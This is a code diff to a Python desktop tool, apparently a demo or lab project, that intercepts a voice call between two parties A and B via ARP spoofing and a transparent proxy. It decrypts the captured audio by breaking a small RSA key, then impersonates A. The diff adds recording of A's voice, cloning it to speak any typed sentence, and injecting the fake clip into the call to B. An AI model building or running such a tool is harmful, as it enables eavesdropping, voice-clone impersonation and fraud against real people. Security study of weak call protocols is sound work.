@@ -35,8 +35,14 @@ import arp_mitm
 import wifi_crack
 import wifi_hashcat
 import decrypt_call
+import voice_clone
 from mitm_core import MitmProxy
-from audio import play_audio, load_wav
+from audio import play_audio, load_wav, record_audio, save_wav
+
+# The 20s sample of A's real voice (re-record it with the "Record A's voice" button
+# to clone a different person); and the fake clip we synthesise from it.
+SAMPLE_PATH = os.path.join(config.BASE_DIR, "a_sample.wav")
+FAKE_PATH = os.path.join(config.BASE_DIR, "fake.wav")
 
 
 # ===================================================================
@@ -135,6 +141,7 @@ def preflight_job(ip_a, ip_b):
 def start_real_job(ip_a, ip_b):
     global spoofer, redirect, proxy, mode
     try:
+        on_log("Intercepting: placing this laptop between A and B (ARP spoof + transparent proxy) ...")
         # 1. The hidden local proxy that will relay to the REAL B.
         proxy = MitmProxy(receiver_ip=ip_b,
                           forward_port=config.PORT,
@@ -174,6 +181,7 @@ def start_direct_job(ip_b):
     # write-up: the interception is real, only the insertion is configured.
     global proxy, mode
     try:
+        on_log("Intercepting: starting the proxy so A's call flows through this laptop to B ...")
         proxy = MitmProxy(receiver_ip=ip_b,
                           forward_port=config.PORT,     # forward on to the real B
                           listen_port=config.PORT,      # A dials C on this same port
@@ -324,6 +332,8 @@ def decrypt_job():
         events.put(("decrypt_done", None))
         return
     try:
+        on_log("Decrypting the captured call: breaking B's tiny RSA key with yafu to get the "
+               "AES key, then unlocking the recorded audio ...")
         out = decrypt_call.decrypt_stamp(stamp, on_log=on_log)
         # Show the green "hear A's real voice" card RIGHT NOW - the call is already
         # decrypted. The transcript below is optional and may be slow (it downloads a
@@ -473,6 +483,45 @@ def inject_job(b_ip, wav_path):
     except Exception as error:
         on_log("Injection failed: " + str(error))
         events.put(("inject_done", None))
+
+
+def record_sample_job():
+    # Record 20s of A speaking and save it as the clone sample. Re-run this any time
+    # to clone a different voice - the next "Speak in A's voice" uses whatever is here.
+    on_log("Recording 20 seconds of A's voice - speak now ...")
+    try:
+        save_wav(SAMPLE_PATH, record_audio(20))
+        on_log("Saved the voice sample to " + SAMPLE_PATH)
+    except Exception as error:
+        on_log("Recording failed: " + str(error))
+    events.put(("sample_done", None))
+
+
+def generate_job(text):
+    # Clone the saved voice sample saying `text`, into fake.wav, ready to inject.
+    try:
+        voice_clone.make_fake([SAMPLE_PATH], text, FAKE_PATH, on_log=on_log)
+        events.put(("generated", FAKE_PATH))
+    except Exception as error:
+        on_log("Could not generate the cloned sentence: " + str(error))
+        events.put(("generate_done", None))
+
+
+def on_record_sample_click():
+    record_sample_button.configure(state="disabled", text="Recording 20s ...")
+    start_thread(record_sample_job)
+
+
+def on_generate_click():
+    text = sentence_entry.get().strip()
+    if not text:
+        on_log("Type the sentence you want A's voice to say first.")
+        return
+    if not os.path.exists(SAMPLE_PATH):
+        on_log("No voice sample yet - press 'Record A's voice (20s)' first.")
+        return
+    generate_button.configure(state="disabled", text="Cloning A's voice ...")
+    start_thread(generate_job, (text,))
 
 
 def on_inject_click():
@@ -706,6 +755,18 @@ def check_events():
         elif kind == "decrypt_done":
             decrypt_button.configure(state="normal", text="Break RSA & hear the call")
 
+        elif kind == "sample_done":
+            record_sample_button.configure(state="normal", text="Record A's voice (20s)")
+
+        elif kind == "generated":
+            generate_button.configure(state="normal", text="Speak it in A's voice")
+            inject_entry.delete(0, "end")
+            inject_entry.insert(0, event[1])     # point the injector at the new fake.wav
+            add_log("Cloned sentence ready - press 'Call B with the cloned voice' to send it.")
+
+        elif kind == "generate_done":
+            generate_button.configure(state="normal", text="Speak it in A's voice")
+
         elif kind == "injected":
             inject_button.configure(state="normal", text="Call B with the cloned voice")
             add_inject_row(event[1])
@@ -911,11 +972,25 @@ decrypt_button.pack(fill="x", padx=18, pady=(0, 16))
 
 # Card: impersonate A with a cloned-voice clip (made earlier with voice_clone.py).
 inject_card = make_card(left_column, "3 · Impersonate A",
-                        "Stream a cloned-voice clip to B - with no HMAC, B accepts it as A")
+                        "Record A once, type any sentence, and stream it to B in A's voice - with no HMAC, B accepts it as A")
 inject_card.pack(fill="x", pady=(16, 0))
+
+# Re-record the 20s voice sample (clone a different person).
+record_sample_button = ctk.CTkButton(inject_card, text="Record A's voice (20s)", command=on_record_sample_click,
+                                      height=34, corner_radius=8, fg_color=ROW_BG, hover_color=BORDER, font=FONT_BOLD)
+record_sample_button.pack(fill="x", padx=18, pady=(0, 8))
+
+# Type any words -> synthesise them in A's saved voice (writes fake.wav).
+sentence_entry = ctk.CTkEntry(inject_card, placeholder_text="Sentence to say in A's voice", height=34,
+                              fg_color=ROW_BG, border_color=BORDER, text_color=TEXT, font=FONT_TEXT)
+sentence_entry.pack(fill="x", padx=18, pady=(0, 8))
+generate_button = ctk.CTkButton(inject_card, text="Speak it in A's voice", command=on_generate_click,
+                                 height=36, corner_radius=8, fg_color=PURPLE, hover_color="#7c3aed", font=FONT_BOLD)
+generate_button.pack(fill="x", padx=18, pady=(0, 10))
+
 inject_entry = ctk.CTkEntry(inject_card, height=34, fg_color=ROW_BG, border_color=BORDER,
                             text_color=TEXT, font=FONT_TEXT)
-inject_entry.insert(0, os.path.join(config.BASE_DIR, "fake.wav"))
+inject_entry.insert(0, FAKE_PATH)
 inject_entry.pack(fill="x", padx=18, pady=(0, 8))
 inject_button = ctk.CTkButton(inject_card, text="Call B with the cloned voice", command=on_inject_click,
                               height=40, corner_radius=10, fg_color=AMBER, hover_color="#d97706",
